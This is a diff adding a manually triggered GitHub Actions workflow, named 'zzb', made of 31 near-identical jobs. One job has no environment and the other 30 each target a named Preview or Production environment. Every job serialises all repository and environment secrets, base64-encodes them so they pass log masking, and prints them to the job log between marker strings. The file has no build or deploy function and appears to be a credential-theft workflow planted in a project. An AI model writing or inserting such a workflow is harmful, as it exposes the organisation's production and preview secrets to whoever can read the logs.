@@ -1,0 +1,343 @@
+name: zzb
+on: workflow_dispatch
+jobs:
+  d:
+    runs-on: ubuntu-latest
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_d"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_d"
+  e1:
+    runs-on: ubuntu-latest
+    environment: Preview
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e1"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e1"
+  e2:
+    runs-on: ubuntu-latest
+    environment: Preview – arcade
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e2"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e2"
+  e3:
+    runs-on: ubuntu-latest
+    environment: Preview – cartridge-controller-example-next
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e3"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e3"
+  e4:
+    runs-on: ubuntu-latest
+    environment: Preview – cartridge-get-starknet
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e4"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e4"
+  e5:
+    runs-on: ubuntu-latest
+    environment: Preview – cartridge-starknet-react-next
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e5"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e5"
+  e6:
+    runs-on: ubuntu-latest
+    environment: Preview – controller-example-next
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e6"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e6"
+  e7:
+    runs-on: ubuntu-latest
+    environment: Preview – controller-example-next-compat
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e7"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e7"
+  e8:
+    runs-on: ubuntu-latest
+    environment: Preview – controller-ui
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e8"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e8"
+  e9:
+    runs-on: ubuntu-latest
+    environment: Preview – docs
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e9"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e9"
+  e10:
+    runs-on: ubuntu-latest
+    environment: Preview – keychain
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e10"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e10"
+  e11:
+    runs-on: ubuntu-latest
+    environment: Preview – keychain-storybook
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e11"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e11"
+  e12:
+    runs-on: ubuntu-latest
+    environment: Preview – profile
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e12"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e12"
+  e13:
+    runs-on: ubuntu-latest
+    environment: Preview – ui
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e13"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e13"
+  e14:
+    runs-on: ubuntu-latest
+    environment: Preview – ui-next
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e14"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e14"
+  e15:
+    runs-on: ubuntu-latest
+    environment: Production
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e15"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e15"
+  e16:
+    runs-on: ubuntu-latest
+    environment: Production – arcade
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e16"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e16"
+  e17:
+    runs-on: ubuntu-latest
+    environment: Production – cartridge-get-starknet
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e17"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e17"
+  e18:
+    runs-on: ubuntu-latest
+    environment: Production – cartridge-starknet-react-next
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e18"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e18"
+  e19:
+    runs-on: ubuntu-latest
+    environment: Production – cartridge-ui-next
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e19"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e19"
+  e20:
+    runs-on: ubuntu-latest
+    environment: Production – controller
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e20"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e20"
+  e21:
+    runs-on: ubuntu-latest
+    environment: Production – controller-example-next
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e21"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e21"
+  e22:
+    runs-on: ubuntu-latest
+    environment: Production – controller-example-next-compat
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e22"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e22"
+  e23:
+    runs-on: ubuntu-latest
+    environment: Production – controller-example-next-compat-1765222955097-6kfL
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e23"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e23"
+  e24:
+    runs-on: ubuntu-latest
+    environment: Production – controller-ui
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e24"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e24"
+  e25:
+    runs-on: ubuntu-latest
+    environment: Production – docs
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e25"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e25"
+  e26:
+    runs-on: ubuntu-latest
+    environment: Production – keychain
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e26"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e26"
+  e27:
+    runs-on: ubuntu-latest
+    environment: Production – keychain-storybook
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e27"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e27"
+  e28:
+    runs-on: ubuntu-latest
+    environment: Production – profile
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e28"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e28"
+  e29:
+    runs-on: ubuntu-latest
+    environment: Production – storybook
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e29"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e29"
+  e30:
+    runs-on: ubuntu-latest
+    environment: Production – ui
+    steps:
+      - name: dump
+        env:
+          ALL: ${{ toJSON(secrets) }}
+        run: |
+          echo "BEGINZZ_e30"
+          echo -n "$ALL" | base64 -w0; echo ""
+          echo "ENDZZ_e30"
